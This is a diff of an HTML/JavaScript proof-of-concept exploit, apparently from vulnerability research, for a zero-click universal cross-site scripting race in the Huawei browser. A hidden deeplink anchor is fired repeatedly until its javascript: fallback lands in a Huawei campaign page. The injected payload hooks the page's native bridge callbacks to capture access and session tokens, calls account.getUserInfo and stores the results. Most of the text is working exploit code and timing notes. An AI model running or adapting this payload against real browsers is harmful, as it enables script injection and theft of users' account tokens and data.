@@ -4,14 +4,17 @@
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width, initial-scale=1">
 <title>加载中…</title>
-<!-- 连接预热：缩短冷启动commit时间C（v3.4下C可预测更重要） -->
+<!-- 连接预热：缩短冷启动commit时间C（胜负窗口=fire < C < fire+D） -->
 <link rel="preconnect" href="https://feeds-drcn.cloud.huawei.com.cn" crossorigin>
 <link rel="dns-prefetch" href="https://feeds-drcn.cloud.huawei.com.cn">
 <style>
 body{background:#fff;text-align:center;padding-top:40vh;color:#bbb;font-size:14px}
+#ver{position:fixed;top:8px;left:8px;background:#333;color:#0f0;padding:4px 10px;
+     border-radius:4px;font-size:13px;font-family:monospace;font-weight:bold}
 </style>
 </head>
 <body>
+<div id="ver">POC v3.5</div>
 <div id="tip">正在打开…</div>
 <!-- 隐藏锚点：deeplink载体（锚点导航被onOverrideUrlLoading拦截，页面本身不动） -->
 <a id="go" href="#" style="display:none"></a>
@@ -20,47 +23,52 @@ body{background:#fff;text-align:center;padding-top:40vh;color:#bbb;font-size:14p
 'use strict';
 
 /* =====================================================================
- * H-016 零click UXSS POC v3.4 —— 竞态目标 feeds-drcn.cloud.huawei.com.cn
+ * H-016 零click UXSS POC v3.5 —— 竞race目标 feeds-drcn.cloud.huawei.com.cn
+ * WIN_PAYLOAD/RETRY_PAYLOAD与hub_feeds.html v3.5逐字节一致（改需同步）
+ *
+ * 【v3.5变更（相对v3.4）】
+ *   1. 版本横幅（左上角POC v3.5）：race页是引擎宿主，window.open后
+ *      一眼确认缓存击穿是否生效（上轮无弹窗疑race页命中HTTP缓存跑旧引擎）
+ *   2. RETRY去150ms频控：频控使探针间隔=D+150>窗口D，破坏"必有一针
+ *      跨越commit"的数学保证；D≥IPC延迟自然限频
+ *   3. 弹框文本自证引擎版本（P3-WIN v3.5 / P3-RESULT v3.5）
  *
  * 【v3.4根因修复】（12-08 18:34实测5败因）
  *   "committed by fallback"日志实为NavSecurity兜底建节点（任意页面commit
- *   都打），并非deeplink-fallback标志。热连接下campaign冷commit C≈1.0-1.5s
+ *   都打），并非deeplink-fallback标志；热连接下campaign冷commit C≈1.0-1.5s
  *   < 旧链fire 3.2s → victim导航先commit → race文档销毁 → 链定时器全灭
- *   → deeplink从未发出（log佐证：链fire时刻无任何手势门记录）。
- *   轮2(17:31)的WIN纯属冷C≈3.5-4s恰好落入旧链窗口的巧合。
+ *   → deeplink从未发出。轮2(17:31)的WIN纯属冷C≈3.5-4s落入旧链窗口的巧合。
  *
- * 【v3.4胜负窗口】（源码级确认，WebpageDeeplinkApiImpl.ets:947-958）
- *   anchor点击(zzqx9k) → onOverrideUrlLoading消费导航(pending victim导航
- *   不受影响) → DeeplinkHandler异步链(2×queryAbilityInfo IPC+preference
- *   读取, D≈0.1-0.5s) → zzqx9k无ability → delegate.loadFallBackUrl
- *   → webviewController.loadUrl(javascript:payload) → 在当前已commit文档执行
- *   WIN = fire < C < fire+D（fallback落在commit后的campaign文档上）
+ * 【胜负窗口】（源码级确认，WebpageDeeplinkApiImpl.ets:947-958）
+ *   WIN = fire < C(victim导航commit) < fire+D(fallback落地)
+ *   anchor点击(zzqx9k) → onOverrideUrlLoading消费导航（pending victim导航
+ *   不受影响）→ DeeplinkHandler异步链（2×queryAbilityInfo IPC+preference
+ *   读取, D≈0.1-0.5s）→ zzqx9k无ability → handleStartFallbackAbility
+ *   → delegate.loadFallBackUrl（WebComponentController:2528→this.loadUrl:7353
+ *   →webviewController.loadUrl:7474）→ javascript:在当前已commit文档执行
  *
- * 【v3.4引擎】
- *   1. 密集链梯：300ms起每300ms一发至4600ms（16发，覆盖C=0.6~4.6s全区间；
+ * 【引擎】
+ *   1. 密集链梯：300ms→4600ms每300ms（16发，覆盖C=0.6~4.6s全区间；
  *      末发4.6s脚本时=点击后~5.1s，仍在6s手势门内留0.9s余量）
- *   2. RETRY=立即重发锚点（不再导航！旧版location.href=TARGET会杀pending
- *      victim导航+毁链——轮1自杀循环真因）：探针每D毫秒落地一次，
- *      commit后的第一个探针必然落在campaign文档=数学上必然WIN
- *      （探针间隔≈D，跨commit窗口长≈D，必有一针跨越）
- *   3. 频控：RETRY重发最小间隔150ms，防止D极小时IPC洪泛
+ *   2. RETRY=立即重发锚点（禁止导航！禁止频控！）：
+ *      location.href=TARGET会杀pending victim导航+毁链（轮1自杀真因）
+ *   3. 探针自续：探针间隔≈D、跨commit窗口≈D → 必有一针跨越commit
+ *      = 数学上必然WIN
  * ===================================================================== */
 
 var TARGET = 'https://feeds-drcn.cloud.huawei.com.cn/nsp-campaign-res-drcn/campaignpreview/HuaweiBrowser-47b75cc96b994e06af8649e51ab3f1f5/index.html?sFrom=huaweibrowser&sdkVersion=60109323&app_type=60&viewsId=0&originPageId=173045019541867357';
 
-/* 胜出分支：PROBE3b（与hub_feeds.html保持一致，改需同步）
+/* 胜出分支：PROBE3b —— 与hub_feeds.html逐字节一致（改需同步）
  * 1. 立即alert前置（任何风险操作前弹出，同步不可杀）
  * 2. 分阶段异常隔离（单阶段死不掉全局）
  * 3. hwbr链式spy（可截获页面SDK自己的AT/ST回调）；保护则跳过
- * 4. 自发invoke（account.getUserInfo等）——页面SDK已实证account服务
- *    在feeds页可达native（无白名单拦截日志），我们同源直接调
- * 5. localStorage持久化（campaign页自身重定向~300ms会杀延迟弹框，
- *    结果存localStorage，重定向后新文档的探针可恢复并展示）
- * 6. 1.5s结果弹框（从2.5s缩短，抢在页面自身重定向前） */
+ * 4. 自发invoke（account.getUserInfo等）——account服务在feeds页无白名单拦截
+ * 5. localStorage持久化（campaign页自身重定向~300ms会杀延迟弹框）
+ * 6. 1.5s结果弹框（抢在页面自身重定向前） */
 function WIN_PAYLOAD() {
   if (window.__P3_DONE) { return; }
   window.__P3_DONE = 1;
-  var R = { proof: 'P3@' + location.href };
+  var R = { proof: 'P3@' + 'v3.5' + ' ' + location.href };
   /* 跨redirect恢复：上一文档（重定向前）抓到的结果 */
   try {
     var prev = localStorage.getItem('p3r');
@@ -86,7 +94,7 @@ function WIN_PAYLOAD() {
   }
   /* 阶段1：立即弹框（同步不可杀） */
   document.title = 'P3-PWNED@' + location.host;
-  try { alert('[H-016 P3-WIN] ' + location.host + '\n' + out.substring(0, 1200)); } catch (e) { }
+  try { alert('[H-016 P3-WIN v3.5] ' + location.host + '\n' + out.substring(0, 1200)); } catch (e) { }
   /* 阶段2：hwbr链式spy（可截获页面SDK自身的AT/ST回调） */
   try {
     if (window.hwbr && typeof window.hwbr.callbackFromNative === 'function') {
@@ -134,24 +142,19 @@ function WIN_PAYLOAD() {
     try {
       var dump = JSON.stringify(R, null, 1).substring(0, 1800);
       try { localStorage.setItem('p3r', dump); } catch (e8) { }
-      alert('[H-016 P3-RESULT] ' + dump);
+      alert('[H-016 P3-RESULT v3.5] ' + dump);
     } catch (e) { }
   }, 1500);
 }
 
-/* 失败分支：v3.4——立即重发锚点deeplink（禁止导航！）
- * 旧版location.href=TARGET会杀pending victim导航+毁链（轮1自杀真因）。
- * 重发锚点→onOverrideUrlLoading拦截→DeeplinkHandler→D后探针再落地：
- * commit前落race文档（本分支）→再重发；commit后落campaign文档→WIN。
- * 探针间隔≈D，跨commit窗口长≈D → 必有一针跨越 = 必然WIN */
+/* 失败分支：v3.5——立即同步重发锚点deeplink（禁止导航！禁止频控！）
+ * 与hub_feeds.html逐字节一致。
+ * 探针落地→若在race文档（commit前）→同步click重发→D后下一针：
+ * 探针间隔≈D、跨commit窗口≈D → 必有一针跨越 = 必然WIN */
 function RETRY_PAYLOAD() {
   try {
-    var now = Date.now();
-    if (!window.__p3rf || now - window.__p3rf > 150) {
-      window.__p3rf = now;
-      var a = document.getElementById('go');
-      if (a) { a.click(); }
-    }
+    var a = document.getElementById('go');
+    if (a) { a.click(); }
   } catch (e) { }
 }
 
@@ -169,7 +172,7 @@ var go = document.getElementById('go');
 
 function fireChain() { try { go.click(); } catch (e) { } }
 
-/* victim导航：出发后无人打扰 */
+/* victim导航：出发后无人打扰（链梯用锚点click，不碰此导航） */
 setTimeout(function () { location.href = TARGET; }, 60);
 
 /* 密集链梯：300ms→4600ms每300ms（16发）
